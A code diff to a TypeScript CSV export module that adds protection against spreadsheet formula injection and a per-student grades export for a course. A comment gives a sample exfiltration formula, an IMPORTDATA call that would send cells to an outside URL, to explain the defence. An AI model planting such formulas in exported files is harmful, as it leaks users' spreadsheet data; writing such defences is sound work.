@@ -1,3 +1,5 @@
+import { toArgentinaIso } from '@/lib/dates'
+import type { CheckpointGrades } from '@/lib/data/grades'
 import type { GroupAssignmentAcceptances } from '@/lib/data/groups'
 import type { AssignmentAcceptances } from '@/lib/data/invitations'
 import type { RepositorySnapshot } from '@/lib/github/repositories'
@@ -11,9 +13,22 @@ export function toCsv(rows: string[][]): string {
   return rows.map((row) => row.map(quote).join(',')).join('\n') + '\n'
 }
 
-/** RFC 4180 quoting */
+/** RFC 4180 quoting, after defusing formulas */
 function quote(value: string): string {
-  return `"${value.replaceAll('"', '""')}"`
+  return `"${defuse(value).replaceAll('"', '""')}"`
+}
+
+/**
+ * A field a spreadsheet would run as a formula gets a leading `'`, which
+ * Sheets and Excel read as "this is text" — OWASP's fix for CSV injection.
+ * Quoting alone does not stop it. Team names are what students type, and
+ * these files are pasted into the cátedra's spreadsheet, where
+ * `=IMPORTDATA("https://…?"&A2)` would send its cells away. Nothing these
+ * exports write starts with these characters legitimately: no number in them
+ * is negative.
+ */
+function defuse(value: string): string {
+  return /^[=+\-@\t\r]/.test(value) ? `'${value}` : value
 }
 
 /**
@@ -95,4 +110,166 @@ function repositoryColumns(
 ): [string, string] {
   const repo = repoId === null ? undefined : snapshots.get(repoId)
   return [repo?.fullName.split('/')[1] ?? '', repo?.htmlUrl ?? '']
+}
+
+/** One student of the grades export, whatever the kind of assignment */
+export type GradeStudent = {
+  identifier: string
+  githubLogin: string | null
+  /** Empty on an individual assignment and for a student on no team */
+  groupName: string
+  /** The repository the student hands in through: their own or their team's */
+  repoId: number | null
+}
+
+/** The students of an individual assignment in `studentsCsv`'s order */
+export function individualGradeStudents(
+  acceptances: Pick<AssignmentAcceptances, 'entries' | 'unlinkedAccounts'>,
+): GradeStudent[] {
+  return [
+    ...acceptances.entries.map((entry) => ({
+      identifier: entry.identifier,
+      githubLogin: entry.githubLogin,
+      groupName: '',
+      repoId: entry.repoId,
+    })),
+    ...acceptances.unlinkedAccounts.map((account) => ({
+      identifier: '',
+      githubLogin: account.githubLogin,
+      groupName: '',
+      repoId: account.repoId,
+    })),
+  ]
+}
+
+/**
+ * The members of a group assignment in `teamsCsv`'s order, each carrying the
+ * team's repository: every member gets the team's entrega. A team with no
+ * members has nobody to grade and is left out, unlike `teamsCsv`.
+ */
+export function groupGradeStudents(
+  acceptances: Pick<GroupAssignmentAcceptances, 'teams' | 'studentsNotOnTeam' | 'identifiers'>,
+): GradeStudent[] {
+  return [
+    ...acceptances.teams.flatMap((team) =>
+      team.members.map((member) => ({
+        identifier: acceptances.identifiers.get(member.userId) ?? '',
+        githubLogin: member.githubLogin,
+        groupName: team.title,
+        repoId: team.repoId,
+      })),
+    ),
+    ...acceptances.studentsNotOnTeam.map((student) => ({
+      identifier: student.identifier,
+      githubLogin: student.githubLogin,
+      groupName: '',
+      repoId: null,
+    })),
+  ]
+}
+
+const DAY_MS = 24 * 60 * 60 * 1000
+
+/**
+ * The grades export, long format: one row per student × entrega, so a
+ * spreadsheet pivots it however the cátedra grades. A student with no
+ * submission is still a row, with the submission columns empty, and an
+ * assignment with no entregas gives one row per student with every entrega
+ * column empty — the file is always the whole roster.
+ *
+ * Dates are ISO 8601 at −03:00, numbers use a decimal point, booleans are
+ * `true`/`false`. `days_late` reads against the deadline, never against
+ * `closed_at`, which is the teacher's manual close (see docs/entregas.md).
+ */
+export function gradesCsv(
+  students: GradeStudent[],
+  snapshots: Map<number, RepositorySnapshot>,
+  checkpoints: CheckpointGrades[],
+): string {
+  const rows = [
+    [
+      'roster_identifier',
+      'github_username',
+      'group_name',
+      'student_repository_url',
+      'checkpoint',
+      'deadline_at',
+      'closed_at',
+      'submitted_at',
+      'sha',
+      'days_late',
+      'late_justified',
+      'extension_until',
+      'autograder_status',
+      'score',
+      'max_score',
+      'tests_passed',
+      'tests_total',
+      'results_published',
+      'has_feedback',
+    ],
+  ]
+
+  for (const student of students) {
+    const repo = student.repoId === null ? undefined : snapshots.get(student.repoId)
+    const studentColumns = [
+      student.identifier,
+      student.githubLogin ?? '',
+      student.groupName,
+      repo?.htmlUrl ?? '',
+    ]
+
+    if (checkpoints.length === 0) {
+      rows.push([...studentColumns, ...Array<string>(15).fill('')])
+      continue
+    }
+
+    for (const checkpoint of checkpoints) {
+      const grade = student.repoId === null ? undefined : checkpoint.byRepoId.get(student.repoId)
+      const exemptUntil =
+        student.repoId === null ? undefined : checkpoint.exemptUntil.get(student.repoId)
+
+      rows.push([
+        ...studentColumns,
+        checkpoint.title ?? '',
+        date(checkpoint.deadlineAt),
+        date(checkpoint.closedAt),
+        date(grade?.submittedAt ?? null),
+        grade?.sha ?? '',
+        grade ? daysLate(grade.submittedAt, checkpoint.deadlineAt) : '',
+        grade ? String(grade.lateJustified) : '',
+        date(exemptUntil ?? null),
+        grade?.autograderStatus ?? '',
+        num(grade?.score),
+        num(grade?.maxScore),
+        num(grade?.testsPassed),
+        num(grade?.testsTotal),
+        String(checkpoint.resultsPublishedAt !== null),
+        grade ? String(grade.hasFeedback) : '',
+      ])
+    }
+  }
+
+  return toCsv(rows)
+}
+
+function date(value: Date | null): string {
+  return value ? toArgentinaIso(value) : ''
+}
+
+function num(value: number | null | undefined): string {
+  return value === null || value === undefined ? '' : String(value)
+}
+
+/**
+ * Unrounded: how to round is part of the cátedra's lateness policy, which
+ * lives in the spreadsheet (ROUNDUP), so this only measures. 0 when on time or
+ * with no deadline. Ten decimals rather than `String(days)`, which writes a
+ * few milliseconds late as `1.1574074074074074e-8`: ten keep one millisecond
+ * (1.16e-8 days) above zero, and the trailing zeros go so 2 days reads `2`.
+ */
+function daysLate(submittedAt: Date, deadlineAt: Date | null): string {
+  if (!deadlineAt) return '0'
+  const lateMs = Math.max(0, submittedAt.getTime() - deadlineAt.getTime())
+  return (lateMs / DAY_MS).toFixed(10).replace(/\.?0+$/, '')
 }
